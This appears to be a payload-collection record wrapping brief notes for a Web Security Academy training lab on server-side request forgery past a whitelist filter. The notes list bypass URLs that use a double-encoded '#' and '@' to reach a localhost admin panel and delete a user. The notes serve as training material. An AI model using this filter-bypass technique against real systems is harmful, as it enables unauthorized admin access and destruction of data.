@@ -1,0 +1,18 @@
+id: wsa/ssrf/lab-04/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Ssrf
+tags:
+- wsa
+- ssrf
+source_repo: Web-Security-Academy-Series
+source_path: ssrf/lab-04/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/ssrf/lab-04/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: afd52162da63361a34be3b1223e2f8f63e4ae14e307a494b2a4e70a5c44e5fe1
+ingest_hash: afd52162da63361a34be3b1223e2f8f63e4ae14e307a494b2a4e70a5c44e5fe1
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #4 - SSRF with whitelist-based input filter\n\nVulnerable feature - stock check functionality\n\nGoal - change the stock check URL to access the admin interface at http://localhost/admin and delete the user carlos. \n\nAnalysis:\n\nlocalhost: http://localhost%2523@stock.weliketoshop.net\nadmin interface: http://localhost%2523@stock.weliketoshop.net/admin\ndelete user: http://localhost%2523@stock.weliketoshop.net/admin/delete?username=carlos"
